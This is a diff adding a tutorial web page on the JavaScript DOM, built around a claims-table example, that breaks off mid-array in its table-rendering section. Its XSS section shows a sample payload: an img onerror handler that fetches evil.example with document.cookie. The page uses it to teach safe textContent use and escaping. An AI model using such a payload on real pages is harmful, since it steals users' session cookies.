@@ -1,0 +1,786 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>The DOM · JavaScript · Exec Recall</title>
+  <meta name="description" content="Reading and changing the page from JavaScript: the DOM tree, selecting elements, creating and inserting nodes, textContent vs innerText vs innerHTML (and XSS)…">
+  <link rel="canonical" href="https://execrecall.vercel.app/javascript/the-dom/">
+  <meta property="og:type" content="article">
+  <meta property="og:site_name" content="Exec Recall">
+  <meta property="og:title" content="The DOM · JavaScript · Exec Recall">
+  <meta property="og:description" content="Reading and changing the page from JavaScript: the DOM tree, selecting elements, creating and inserting nodes, textContent vs innerText vs innerHTML (and XSS)…">
+  <meta property="og:url" content="https://execrecall.vercel.app/javascript/the-dom/">
+  <meta property="og:locale" content="en_US">
+  <meta name="twitter:card" content="summary">
+  <meta name="twitter:title" content="The DOM · JavaScript · Exec Recall">
+  <meta name="twitter:description" content="Reading and changing the page from JavaScript: the DOM tree, selecting elements, creating and inserting nodes, textContent vs innerText vs innerHTML (and XSS)…">
+  <meta name="author" content="Rohit R">
+  <meta property="article:modified_time" content="2026-12-08">
+  <script type="application/ld+json">{"@context":"https://schema.org","@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"Home","item":"https://execrecall.vercel.app/"},{"@type":"ListItem","position":2,"name":"JavaScript","item":"https://execrecall.vercel.app/javascript/"},{"@type":"ListItem","position":3,"name":"The DOM","item":"https://execrecall.vercel.app/javascript/the-dom/"}]}</script>
+  <script type="application/ld+json">{"@context":"https://schema.org","@type":"TechArticle","headline":"The DOM","description":"Reading and changing the page from JavaScript: the DOM tree, selecting elements, creating and inserting nodes, textContent vs innerText vs innerHTML (and XSS)…","url":"https://execrecall.vercel.app/javascript/the-dom/","dateModified":"2026-12-08","inLanguage":"en","isPartOf":{"@type":"WebSite","name":"Exec Recall","url":"https://execrecall.vercel.app/"},"author":{"@type":"Person","name":"Rohit R"}}</script>
+  <meta name="er-root" content="../../">
+  <meta name="theme-color" content="#7c3aed">
+  <link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'><rect width='32' height='32' rx='8' fill='%236366f1'/><text x='16' y='22' font-size='16' font-family='Arial' font-weight='700' fill='white' text-anchor='middle'>ER</text></svg>">
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;600&display=swap" rel="stylesheet">
+  <link id="hljs-theme" rel="stylesheet" href="../../assets/vendor/hljs-light.css">
+  <link rel="stylesheet" href="../../assets/style.css">
+  <script>
+    // apply saved theme before paint
+    try { if ((localStorage.getItem("tn-theme") || (matchMedia("(prefers-color-scheme: dark)").matches ? "dark" : "light")) === "dark") document.documentElement.dataset.theme = "dark"; } catch (e) {}
+  </script>
+  <script>
+    // Vercel Web Analytics (https://vercel.com/docs/analytics/quickstart); only loads on the live https site
+    window.va = window.va || function () { (window.vaq = window.vaq || []).push(arguments); };
+    if (location.protocol === "https:" && !/^(localhost|127.0.0.1)$/.test(location.hostname)) {
+      var va = document.createElement("script"); va.defer = true; va.src = "/_vercel/insights/script.js"; document.head.appendChild(va);
+    }
+  </script>
+</head>
+<body>
+  <header class="topbar">
+    <button class="icon-btn menu-btn" id="menuBtn" aria-label="Toggle menu">
+      <svg viewBox="0 0 24 24" width="20" height="20"><path d="M3 6h18M3 12h18M3 18h18" stroke="currentColor" stroke-width="2" stroke-linecap="round"/></svg>
+    </button>
+    <a href="../../" class="brand"><span class="brand-logo">ER</span><span class="brand-name" id="brandName">Exec Recall</span></a>
+    <nav class="tech-tabs" id="techTabs"><a class="tech-tab" href="../../csharp/">C# &amp; .NET</a><a class="tech-tab" href="../../sql/">SQL Server</a><a class="tech-tab" href="../../webapi/">Web API</a><a class="tech-tab" href="../../efcore/">EF Core</a><a class="tech-tab" href="../../design-patterns/">Patterns</a><a class="tech-tab" href="../../dsa/">DSA</a><a class="tech-tab" href="../../system-design/">System Design</a><a class="tech-tab active" href="../../javascript/">JS</a><a class="tech-tab" href="../../react/">React</a><a class="tech-tab" href="../../projects/">Projects</a></nav>
+    <button class="search-trigger" id="searchBtn" aria-label="Search notes (Ctrl K)" title="Search notes (Ctrl K)">
+      <svg viewBox="0 0 24 24" width="16" height="16"><circle cx="11" cy="11" r="7" fill="none" stroke="currentColor" stroke-width="2"/><path d="m20 20-3.5-3.5" stroke="currentColor" stroke-width="2" stroke-linecap="round"/></svg>
+      <span>Search notes</span><kbd>Ctrl K</kbd>
+    </button>
+    <a class="icon-btn gh-link" href="https://github.com/rohit-rambade/exec-recall" target="_blank" rel="noopener" aria-label="Contribute on GitHub" title="Contribute on GitHub"><svg viewBox="0 0 16 16" width="18" height="18" aria-hidden="true"><path fill="currentColor" d="M8 0C3.58 0 0 3.58 0 8c0 3.54 2.29 6.53 5.47 7.59.4.07.55-.17.55-.38 0-.19-.01-.82-.01-1.49-2.01.37-2.53-.49-2.69-.94-.09-.23-.48-.94-.82-1.13-.28-.15-.68-.52-.01-.53.63-.01 1.08.58 1.23.82.72 1.21 1.87.87 2.33.66.07-.52.28-.87.51-1.07-1.78-.2-3.64-.89-3.64-3.95 0-.87.31-1.59.82-2.15-.08-.2-.36-1.02.08-2.12 0 0 .67-.21 2.2.82.64-.18 1.32-.27 2-.27.68 0 1.36.09 2 .27 1.53-1.04 2.2-.82 2.2-.82.44 1.1.16 1.92.08 2.12.51.56.82 1.27.82 2.15 0 3.07-1.87 3.75-3.65 3.95.29.25.54.73.54 1.48 0 1.07-.01 1.93-.01 2.2 0 .21.15.46.55.38A8.013 8.013 0 0016 8c0-4.42-3.58-8-8-8z"/></svg></a>
+    <button class="icon-btn" id="themeBtn" aria-label="Toggle theme">
+      <svg class="sun" viewBox="0 0 24 24" width="18" height="18"><circle cx="12" cy="12" r="4" fill="currentColor"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4" stroke="currentColor" stroke-width="2" stroke-linecap="round"/></svg>
+      <svg class="moon" viewBox="0 0 24 24" width="18" height="18"><path d="M21 12.8A9 9 0 1 1 11.2 3a7 7 0 0 0 9.8 9.8z" fill="currentColor"/></svg>
+    </button>
+  </header>
+
+  <div class="layout">
+    <aside class="sidebar" id="sidebar"><div class="side-head"><span class="tech-icon">JS</span><span><h3>JavaScript</h3></span></div>
+      <ul class="side-list"><li><a href="../../javascript/introduction-to-javascript/"><span>Introduction to JavaScript</span></a></li><li><a href="../../javascript/setup-and-tools/"><span>Setup &amp; Tools</span></a></li><li><a href="../../javascript/variables-types-and-values/"><span>Variables, Types &amp; Values</span></a></li><li><a href="../../javascript/operators-and-type-coercion/"><span>Operators &amp; Type Coercion</span></a></li><li><a href="../../javascript/control-flow-and-loops/"><span>Control Flow &amp; Loops</span></a></li><li><a href="../../javascript/functions/"><span>Functions</span></a></li><li><a href="../../javascript/scope-hoisting-and-the-temporal-dead-zone/"><span>Scope, Hoisting &amp; the Temporal Dead Zone</span></a></li><li><a href="../../javascript/closures/"><span>Closures</span></a></li><li><a href="../../javascript/strings-and-template-literals/"><span>Strings &amp; Template Literals</span></a></li><li><a href="../../javascript/numbers-math-and-dates/"><span>Numbers, Math &amp; Dates</span></a></li><li><a href="../../javascript/arrays-and-array-methods/"><span>Arrays &amp; Array Methods</span></a></li><li><a href="../../javascript/objects-in-depth/"><span>Objects in Depth</span></a></li><li><a href="../../javascript/maps-sets-weakmap-and-weakset/"><span>Maps, Sets, WeakMap &amp; WeakSet</span></a></li><li><a href="../../javascript/json-and-data-handling/"><span>JSON &amp; Data Handling</span></a></li><li><a href="../../javascript/destructuring-spread-and-rest-in-depth/"><span>Destructuring, Spread &amp; Rest in Depth</span></a></li><li><a href="../../javascript/the-this-keyword/"><span>The this Keyword</span></a></li><li><a href="../../javascript/prototypes-and-inheritance/"><span>Prototypes &amp; Inheritance</span></a></li><li><a href="../../javascript/classes-in-depth/"><span>Classes in Depth</span></a></li><li><a href="../../javascript/functional-programming-in-javascript/"><span>Functional Programming in JavaScript</span></a></li><li><a href="../../javascript/iterators-and-generators/"><span>Iterators &amp; Generators</span></a></li><li><a href="../../javascript/modules/"><span>Modules</span></a></li><li><a href="../../javascript/the-event-loop/"><span>The Event Loop</span></a></li><li><a href="../../javascript/callbacks-and-promises/"><span>Callbacks &amp; Promises</span></a></li><li><a href="../../javascript/async-await/"><span>Async/Await</span></a></li><li><a href="../../javascript/fetch-api-and-working-with-rest-apis/"><span>Fetch API &amp; Working with REST APIs</span></a></li><li><a href="../../javascript/error-handling/"><span>Error Handling</span></a></li><li><a href="../../javascript/the-dom/" class="active"><span>The DOM</span></a></li><li><a href="../../javascript/events-in-depth/"><span>Events in Depth</span></a></li><li><a href="../../javascript/forms-and-validation-in-the-browser/"><span>Forms &amp; Validation in the Browser</span></a></li><li><a href="../../javascript/browser-storage-and-apis/"><span>Browser Storage &amp; APIs</span></a></li><li><a href="../../javascript/building-a-vanilla-js-app/"><span>Building a Vanilla JS App</span></a></li><li><a href="../../javascript/memory-management-and-performance/"><span>Memory Management &amp; Performance</span></a></li><li><a href="../../javascript/proxy-reflect-and-metaprogramming/"><span>Proxy, Reflect &amp; Metaprogramming</span></a></li><li><a href="../../javascript/security-in-javascript/"><span>Security in JavaScript</span></a></li><li><a href="../../javascript/nodejs-essentials/"><span>Node.js Essentials</span></a></li><li><a href="../../javascript/tooling-npm-bundlers-and-linting/"><span>Tooling: npm, Bundlers &amp; Linting</span></a></li><li><a href="../../javascript/testing-javascript/"><span>Testing JavaScript</span></a></li><li><a href="../../javascript/javascript-coding-challenges/"><span>JavaScript Coding Challenges</span></a></li><li><a href="../../javascript/javascript-interview-questions-and-practice/"><span>JavaScript Interview Questions &amp; Practice</span></a></li></ul></aside>
+    <div class="main-col">
+      <main class="main" id="main"><div class="article"><div class="crumbs"><a href="../../">Home</a><span>/</span><a href="../../javascript/">JavaScript</a><span>/</span><span>The DOM</span></div>
+          <article class="md" id="md"><h1>The DOM</h1>
+<p>Reading and changing the page from JavaScript: the DOM tree, selecting elements, creating and inserting nodes, <code>textContent</code> vs <code>innerText</code> vs <code>innerHTML</code> (and XSS), attributes vs properties, <code>dataset</code>, classes and styles, traversal, removing and replacing, <code>DocumentFragment</code> and <code>&lt;template&gt;</code>, rendering the claims table, reflow and layout thrashing, and how React&#39;s virtual DOM relates.</p>
+<h2>1. What the DOM Is</h2>
+<p>The browser parses HTML into the <strong>Document Object Model</strong>: a tree of node objects that JavaScript can read and change. Changing the tree changes what is on screen.</p>
+<pre><code class="language-html">&lt;!doctype html&gt;
+&lt;html&gt;
+  &lt;body&gt;
+    &lt;h1 id=&quot;title&quot;&gt;Claims&lt;/h1&gt;
+    &lt;table id=&quot;claims&quot;&gt;
+      &lt;tbody&gt;
+        &lt;tr data-id=&quot;1001&quot;&gt;&lt;td&gt;Ravi Kumar&lt;/td&gt;&lt;td&gt;Settled&lt;/td&gt;&lt;/tr&gt;
+      &lt;/tbody&gt;
+    &lt;/table&gt;
+  &lt;/body&gt;
+&lt;/html&gt;
+</code></pre>
+<pre><code class="language-mermaid">flowchart TD
+  D[&quot;document&quot;] --&gt; H[&quot;html&quot;]
+  H --&gt; HEAD[&quot;head&quot;]
+  H --&gt; B[&quot;body&quot;]
+  B --&gt; H1[&quot;h1#title&quot;]
+  H1 --&gt; T1[&quot;text: Claims&quot;]
+  B --&gt; TBL[&quot;table#claims&quot;]
+  TBL --&gt; TB[&quot;tbody&quot;]
+  TB --&gt; TR[&quot;tr data-id=1001&quot;]
+  TR --&gt; TD1[&quot;td&quot;]
+  TR --&gt; TD2[&quot;td&quot;]
+  TD1 --&gt; T2[&quot;text: Ravi Kumar&quot;]
+  TD2 --&gt; T3[&quot;text: Settled&quot;]
+</code></pre>
+<table>
+<thead>
+<tr>
+<th>Term</th>
+<th>Meaning</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>Node</code></td>
+<td>Any item in the tree: elements, text, comments, the document</td>
+</tr>
+<tr>
+<td><code>Element</code></td>
+<td>A tag node (<code>&lt;tr&gt;</code>, <code>&lt;td&gt;</code>); subclass <code>HTMLElement</code>, then <code>HTMLTableRowElement</code>, etc.</td>
+</tr>
+<tr>
+<td>Text node</td>
+<td>The text inside elements, including whitespace between tags</td>
+</tr>
+<tr>
+<td><code>document</code></td>
+<td>Entry point: <code>document.body</code>, <code>document.head</code>, <code>document.documentElement</code> (<code>&lt;html&gt;</code>)</td>
+</tr>
+</tbody></table>
+<ul>
+<li>The DOM is a <strong>live object model</strong>, not the HTML source. View Source shows the original HTML; the DevTools Elements panel shows the current DOM.</li>
+<li>The browser fixes invalid HTML while parsing (for example it inserts the <code>&lt;tbody&gt;</code> above even if you omit it).</li>
+<li>Scripts must run after the elements exist: put <code>&lt;script type=&quot;module&quot;&gt;</code> (deferred by default) or <code>&lt;script defer&gt;</code> in <code>&lt;head&gt;</code>, or listen for <code>DOMContentLoaded</code>.</li>
+</ul>
+<h2>2. Selecting Elements</h2>
+<pre><code class="language-js">const title = document.getElementById(&#39;title&#39;);            // by id, or null
+const table = document.querySelector(&#39;#claims&#39;);           // first CSS match, or null
+const firstPending = document.querySelector(&#39;tr[data-status=&quot;Pending&quot;]&#39;);
+const rows = document.querySelectorAll(&#39;#claims tbody tr&#39;); // static NodeList of all matches
+
+const cells = table.querySelectorAll(&#39;td&#39;);                 // search inside an element
+const byClass = document.getElementsByClassName(&#39;pending&#39;); // live HTMLCollection
+const byTag = document.getElementsByTagName(&#39;tr&#39;);          // live HTMLCollection
+</code></pre>
+<table>
+<thead>
+<tr>
+<th>Method</th>
+<th>Returns</th>
+<th>Live?</th>
+<th>Notes</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>getElementById(id)</code></td>
+<td>Element or <code>null</code></td>
+<td>-</td>
+<td>Fastest; only on <code>document</code></td>
+</tr>
+<tr>
+<td><code>querySelector(css)</code></td>
+<td>Element or <code>null</code></td>
+<td>-</td>
+<td>Any CSS selector</td>
+</tr>
+<tr>
+<td><code>querySelectorAll(css)</code></td>
+<td><code>NodeList</code></td>
+<td><strong>Static</strong> snapshot</td>
+<td>Has <code>forEach</code>; spread to get an array</td>
+</tr>
+<tr>
+<td><code>getElementsByClassName(c)</code></td>
+<td><code>HTMLCollection</code></td>
+<td><strong>Live</strong></td>
+<td>No <code>forEach</code></td>
+</tr>
+<tr>
+<td><code>getElementsByTagName(t)</code></td>
+<td><code>HTMLCollection</code></td>
+<td><strong>Live</strong></td>
+<td></td>
+</tr>
+<tr>
+<td><code>el.children</code></td>
+<td><code>HTMLCollection</code></td>
+<td><strong>Live</strong></td>
+<td>Elements only</td>
+</tr>
+<tr>
+<td><code>el.childNodes</code></td>
+<td><code>NodeList</code></td>
+<td><strong>Live</strong></td>
+<td>Includes text and comment nodes</td>
+</tr>
+</tbody></table>
+<h3>Live vs static: the classic bug</h3>
+<pre><code class="language-js">const pending = document.getElementsByClassName(&#39;pending&#39;);   // live
+for (let i = 0; i &lt; pending.length; i++) {
+  pending[i].classList.remove(&#39;pending&#39;);   // element leaves the collection immediately
+}
+// Only every other element was processed: indexes shifted under the loop.
+
+// Fix: use a static snapshot
+document.querySelectorAll(&#39;.pending&#39;).forEach(el =&gt; el.classList.remove(&#39;pending&#39;));
+// or: [...document.getElementsByClassName(&#39;pending&#39;)].forEach(...)
+</code></pre>
+<p><strong>Convert to arrays</strong> for <code>map</code>/<code>filter</code>: <code>[...nodeList]</code> or <code>Array.from(nodeList)</code>.</p>
+<pre><code class="language-js">const ids = [...document.querySelectorAll(&#39;#claims tr[data-id]&#39;)].map(tr =&gt; Number(tr.dataset.id));
+</code></pre>
+<p>Always handle <code>null</code>: <code>document.querySelector(&#39;#missing&#39;).textContent = &#39;x&#39;</code> throws <code>TypeError: Cannot set properties of null</code>.</p>
+<h2>3. Creating and Inserting Elements</h2>
+<pre><code class="language-js">const row = document.createElement(&#39;tr&#39;);
+row.dataset.id = &#39;1002&#39;;
+
+const name = document.createElement(&#39;td&#39;);
+name.textContent = &#39;Ravi Kumar&#39;;
+const status = document.createElement(&#39;td&#39;);
+status.textContent = &#39;Pending&#39;;
+
+row.append(name, status);                 // append several nodes or strings
+document.querySelector(&#39;#claims tbody&#39;).append(row);
+</code></pre>
+<table>
+<thead>
+<tr>
+<th>Method</th>
+<th>Inserts</th>
+<th>Accepts</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>parent.append(...nodes)</code></td>
+<td>As last children</td>
+<td>Nodes and strings (strings become text)</td>
+</tr>
+<tr>
+<td><code>parent.prepend(...nodes)</code></td>
+<td>As first children</td>
+<td>Nodes and strings</td>
+</tr>
+<tr>
+<td><code>el.before(...nodes)</code></td>
+<td>As previous siblings</td>
+<td>Nodes and strings</td>
+</tr>
+<tr>
+<td><code>el.after(...nodes)</code></td>
+<td>As next siblings</td>
+<td>Nodes and strings</td>
+</tr>
+<tr>
+<td><code>el.replaceWith(...nodes)</code></td>
+<td>Replaces <code>el</code></td>
+<td>Nodes and strings</td>
+</tr>
+<tr>
+<td><code>parent.replaceChildren(...nodes)</code></td>
+<td>Replaces all children (empty call clears)</td>
+<td>Nodes and strings</td>
+</tr>
+<tr>
+<td><code>parent.appendChild(node)</code></td>
+<td>Last child (older API)</td>
+<td>One node; returns it</td>
+</tr>
+<tr>
+<td><code>parent.insertBefore(node, ref)</code></td>
+<td>Before <code>ref</code> (older API)</td>
+<td>One node</td>
+</tr>
+<tr>
+<td><code>el.insertAdjacentHTML(pos, html)</code></td>
+<td>Parsed HTML at a position</td>
+<td>HTML string (XSS risk, see section 4)</td>
+</tr>
+<tr>
+<td><code>el.insertAdjacentElement(pos, el)</code></td>
+<td>Element at a position</td>
+<td>Element</td>
+</tr>
+</tbody></table>
+<pre><code class="language-js">const h1 = document.querySelector(&#39;#title&#39;);
+h1.after(&#39;Showing 7 claims&#39;);                       // text node after the h1
+h1.insertAdjacentHTML(&#39;beforeend&#39;, &#39; &lt;small&gt;(live)&lt;/small&gt;&#39;);
+// positions: &#39;beforebegin&#39; | &#39;afterbegin&#39; | &#39;beforeend&#39; | &#39;afterend&#39;
+</code></pre>
+<p><strong>Moving, not copying:</strong> inserting a node that is already in the document <strong>moves</strong> it. To duplicate, use <code>node.cloneNode(true)</code> (deep clone; event listeners are not copied).</p>
+<h2>4. <code>textContent</code> vs <code>innerText</code> vs <code>innerHTML</code></h2>
+<table>
+<thead>
+<tr>
+<th>Property</th>
+<th>Reads</th>
+<th>Writes</th>
+<th>Cost</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>textContent</code></td>
+<td>All text of all descendants, including hidden elements and <code>&lt;script&gt;</code>/<code>&lt;style&gt;</code> content</td>
+<td>Replaces children with <strong>one text node</strong>; HTML is not parsed</td>
+<td>Cheap</td>
+</tr>
+<tr>
+<td><code>innerText</code></td>
+<td>Only <strong>rendered</strong> text (respects CSS, <code>display:none</code> excluded, line breaks from layout)</td>
+<td>Like <code>textContent</code>, but <code>\n</code> becomes <code>&lt;br&gt;</code></td>
+<td>Triggers layout (reflow) on read</td>
+</tr>
+<tr>
+<td><code>innerHTML</code></td>
+<td>Serialised HTML of the children</td>
+<td><strong>Parses</strong> the string as HTML and replaces children</td>
+<td>Parsing cost; destroys existing nodes and listeners</td>
+</tr>
+</tbody></table>
+<pre><code class="language-js">const cell = document.querySelector(&#39;td&#39;);
+cell.textContent = &#39;&lt;b&gt;Ravi&lt;/b&gt;&#39;;    // shows the literal text &lt;b&gt;Ravi&lt;/b&gt;
+cell.innerHTML   = &#39;&lt;b&gt;Ravi&lt;/b&gt;&#39;;    // shows bold Ravi
+</code></pre>
+<h3>XSS: why <code>innerHTML</code> with data is dangerous</h3>
+<p>Suppose a claim was submitted with this patient name:</p>
+<pre><code class="language-js">const claim = {
+  id: 1008,
+  patient: &#39;&lt;img src=&quot;x&quot; onerror=&quot;fetch(\&#39;https://evil.example/steal?c=\&#39; + document.cookie)&quot;&gt;&#39;,
+  status: &#39;Pending&#39;,
+};
+
+// VULNERABLE: the browser parses the name as HTML, the image fails to load,
+// and onerror runs attacker code in your page with the user&#39;s session.
+row.innerHTML = `&lt;td&gt;${claim.patient}&lt;/td&gt;&lt;td&gt;${claim.status}&lt;/td&gt;`;
+
+// SAFE: text is never parsed as HTML
+const td = document.createElement(&#39;td&#39;);
+td.textContent = claim.patient;      // displays the string literally
+</code></pre>
+<ul>
+<li><code>&lt;script&gt;</code> tags inserted via <code>innerHTML</code> do not run, but event-handler attributes (<code>onerror</code>, <code>onload</code>) and <code>javascript:</code> URLs do.</li>
+<li>Rule: <strong>user or API data goes into <code>textContent</code>, attributes via <code>setAttribute</code>/properties, never into HTML strings</strong>.</li>
+<li>If you must render user HTML (rich text), sanitise it with a library such as DOMPurify. The built-in Sanitizer API / <code>setHTML()</code> is newly shipping; check browser support (caniuse / MDN). Trusted Types and a Content Security Policy add defence in depth (see Security in JavaScript).</li>
+<li>An escaping helper for templates you control:</li>
+</ul>
+<pre><code class="language-js">const escapeHtml = s =&gt; String(s)
+  .replaceAll(&#39;&amp;&#39;, &#39;&amp;amp;&#39;).replaceAll(&#39;&lt;&#39;, &#39;&amp;lt;&#39;).replaceAll(&#39;&gt;&#39;, &#39;&amp;gt;&#39;)
+  .replaceAll(&#39;&quot;&#39;, &#39;&amp;quot;&#39;).replaceAll(&quot;&#39;&quot;, &#39;&amp;#39;&#39;);
+</code></pre>
+<h2>5. Attributes vs Properties</h2>
+<p><strong>Attributes</strong> are what is written in the HTML (always strings). <strong>Properties</strong> are fields on the DOM object (typed, current state). Many are linked, but not all in both directions.</p>
+<pre><code class="language-html">&lt;input id=&quot;amount&quot; type=&quot;number&quot; value=&quot;45000&quot; disabled&gt;
+</code></pre>
+<pre><code class="language-js">const input = document.querySelector(&#39;#amount&#39;);
+
+input.getAttribute(&#39;value&#39;);     // → &quot;45000&quot;  (initial value from HTML)
+input.value;                     // → &quot;45000&quot;  (current value, always a string)
+input.valueAsNumber;             // → 45000
+
+// user types 50000
+input.getAttribute(&#39;value&#39;);     // → &quot;45000&quot;  (attribute unchanged: it is the DEFAULT)
+input.value;                     // → &quot;50000&quot;  (property reflects current state)
+
+input.disabled;                  // → true     (boolean property)
+input.getAttribute(&#39;disabled&#39;);  // → &quot;&quot;       (attribute present, empty string)
+input.disabled = false;          // removes the attribute
+input.setAttribute(&#39;disabled&#39;, &#39;false&#39;);   // still disabled! presence is what counts
+input.removeAttribute(&#39;disabled&#39;);         // correct way via attributes
+
+const link = document.createElement(&#39;a&#39;);
+link.setAttribute(&#39;href&#39;, &#39;/claims/1001&#39;);
+link.getAttribute(&#39;href&#39;);       // → &quot;/claims/1001&quot;
+link.href;                       // → &quot;https://yoursite.example/claims/1001&quot; (resolved URL)
+</code></pre>
+<table>
+<thead>
+<tr>
+<th>Use</th>
+<th>For</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Properties (<code>el.value</code>, <code>el.checked</code>, <code>el.id</code>, <code>el.href</code>)</td>
+<td>Current state, typed values</td>
+</tr>
+<tr>
+<td><code>getAttribute</code> / <code>setAttribute</code> / <code>hasAttribute</code> / <code>removeAttribute</code> / <code>toggleAttribute</code></td>
+<td>Custom attributes, ARIA (<code>aria-expanded</code>), the original HTML value</td>
+</tr>
+</tbody></table>
+<p>Some names differ: attribute <code>class</code> is property <code>className</code> (or <code>classList</code>); attribute <code>for</code> is property <code>htmlFor</code>.</p>
+<h2>6. <code>dataset</code>, <code>classList</code> and Styles</h2>
+<h3><code>data-*</code> attributes and <code>dataset</code></h3>
+<pre><code class="language-js">// &lt;tr data-id=&quot;1002&quot; data-claim-status=&quot;Pending&quot;&gt;
+const tr = document.querySelector(&#39;tr[data-id=&quot;1002&quot;]&#39;);
+tr.dataset.id;                   // → &quot;1002&quot;   (always strings)
+tr.dataset.claimStatus;          // → &quot;Pending&quot; (kebab-case → camelCase)
+tr.dataset.hospital = &#39;Lifeline&#39;;   // adds data-hospital=&quot;Lifeline&quot;
+delete tr.dataset.hospital;      // removes it
+const id = Number(tr.dataset.id);   // convert yourself
+</code></pre>
+<h3><code>classList</code></h3>
+<pre><code class="language-js">tr.classList.add(&#39;pending&#39;, &#39;highlight&#39;);
+tr.classList.remove(&#39;highlight&#39;);
+tr.classList.toggle(&#39;selected&#39;);                       // add if missing, remove if present
+tr.classList.toggle(&#39;overdue&#39;, daysOpen &gt; 30);         // force on/off by condition
+tr.classList.contains(&#39;pending&#39;);                      // → true
+tr.classList.replace(&#39;pending&#39;, &#39;approved&#39;);
+</code></pre>
+<h3>Styles</h3>
+<pre><code class="language-js">tr.style.backgroundColor = &#39;#fff7ed&#39;;     // inline style, camelCase
+tr.style.setProperty(&#39;--accent&#39;, &#39;orange&#39;);   // CSS custom property
+tr.style.removeProperty(&#39;background-color&#39;);
+
+getComputedStyle(tr).display;             // final value after all CSS (read-only, may force layout)
+</code></pre>
+<p>Prefer toggling <strong>classes</strong> defined in CSS over setting many inline styles: easier to theme, override and test.</p>
+<pre><code class="language-css">tr.status-pending  { background: #fef9c3; }
+tr.status-rejected { color: #b91c1c; }
+</code></pre>
+<h2>7. Traversal</h2>
+<pre><code class="language-js">const cell = document.querySelector(&#39;td&#39;);
+
+cell.parentElement;              // &lt;tr&gt;
+cell.closest(&#39;tr&#39;);              // nearest ancestor (or itself) matching a selector
+cell.closest(&#39;table&#39;).id;        // → &quot;claims&quot;
+cell.nextElementSibling;         // next &lt;td&gt; or null
+cell.previousElementSibling;
+cell.parentElement.children;     // live HTMLCollection of &lt;td&gt;s
+tr.firstElementChild; tr.lastElementChild;
+tr.matches(&#39;[data-id=&quot;1001&quot;]&#39;);  // → true/false
+tr.contains(cell);               // → true
+</code></pre>
+<table>
+<thead>
+<tr>
+<th>Element-only (use these)</th>
+<th>Node-level (include text/whitespace nodes)</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>parentElement</code></td>
+<td><code>parentNode</code></td>
+</tr>
+<tr>
+<td><code>children</code></td>
+<td><code>childNodes</code></td>
+</tr>
+<tr>
+<td><code>firstElementChild</code> / <code>lastElementChild</code></td>
+<td><code>firstChild</code> / <code>lastChild</code></td>
+</tr>
+<tr>
+<td><code>nextElementSibling</code> / <code>previousElementSibling</code></td>
+<td><code>nextSibling</code> / <code>previousSibling</code></td>
+</tr>
+</tbody></table>
+<pre><code class="language-js">// Whitespace gotcha
+// &lt;ul&gt;
+//   &lt;li&gt;A&lt;/li&gt;
+// &lt;/ul&gt;
+document.querySelector(&#39;ul&#39;).firstChild;          // → #text &quot;\n  &quot;  (whitespace)
+document.querySelector(&#39;ul&#39;).firstElementChild;   // → &lt;li&gt;A&lt;/li&gt;
+</code></pre>
+<p><code>closest</code> is the workhorse for event delegation (see Events in Depth): <code>event.target.closest(&#39;tr[data-id]&#39;)</code>.</p>
+<h2>8. Removing and Replacing</h2>
+<pre><code class="language-js">document.querySelector(&#39;tr[data-id=&quot;1004&quot;]&#39;).remove();   // remove itself
+
+const tbody = document.querySelector(&#39;#claims tbody&#39;);
+tbody.replaceChildren();                                  // clear all rows (fast and safe)
+// older: tbody.innerHTML = &#39;&#39;;   or   while (tbody.firstChild) tbody.firstChild.remove();
+
+const oldRow = tbody.querySelector(&#39;tr[data-id=&quot;1002&quot;]&#39;);
+oldRow.replaceWith(renderRow(updatedClaim));              // swap in a new row
+
+tbody.removeChild(oldRow);                                // older API on the parent
+</code></pre>
+<p>Removed nodes are garbage-collected once nothing references them. A detached node still referenced from a variable or a <code>Map</code> keeps its memory (see Memory Management &amp; Performance).</p>
+<h2>9. <code>DocumentFragment</code> and Batching</h2>
+<p>A <code>DocumentFragment</code> is a lightweight container that is <strong>not</strong> in the document. Build many nodes in it, then insert once; the fragment&#39;s children move into the DOM and the fragment empties.</p>
+<pre><code class="language-js">const frag = document.createDocumentFragment();
+for (const claim of claims) frag.append(renderRow(claim));
+tbody.append(frag);                  // one insertion into the live DOM
+</code></pre>
+<p>Modern browsers already batch layout until you read layout or the frame ends, so the gain is smaller than it once was; but one insertion is still simpler for the browser and avoids intermediate states. <code>parent.append(...nodes)</code> and <code>replaceChildren(...nodes)</code> with an array achieve the same thing:</p>
+<pre><code class="language-js">tbody.replaceChildren(...claims.map(renderRow));
+</code></pre>
+<h2>10. Rendering the Claims Array into a Table</h2>
+<pre><code class="language-html">&lt;table id=&quot;claims&quot;&gt;
+  &lt;thead&gt;
+    &lt;tr&gt;&lt;th&gt;ID&lt;/th&gt;&lt;th&gt;Patient&lt;/th&gt;&lt;th&gt;Hospital&lt;/th&gt;&lt;th&gt;Amount&lt;/th&gt;&lt;th&gt;Approved&lt;/th&gt;&lt;th&gt;Status&lt;/th&gt;&lt;/tr&gt;
+  &lt;/thead&gt;
+  &lt;tbody&gt;&lt;/tbody&gt;
+  &lt;tfoot&gt;&lt;tr&gt;&lt;td colspan=&quot;3&quot;&gt;Total&lt;/td&gt;&lt;td id=&quot;total&quot;&gt;&lt;/td&gt;&lt;td colspan=&quot;2&quot;&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/tfoot&gt;
+&lt;/table&gt;
+</code></pre>
+<pre><code class="language-js">const claims = [
+  { id: 1001, patient: &#39;Ravi Kumar&#39;,  hospital: &#39;City Care&#39;,   amount: 45000,  approved: 40000,  status: &#39;Settled&#39; },
+  { id: 1002, patient: &#39;Ravi Kumar&#39;,  hospital: &#39;Lifeline&#39;,    amount: 120000, approved: null,   status: &#39;Pending&#39; },
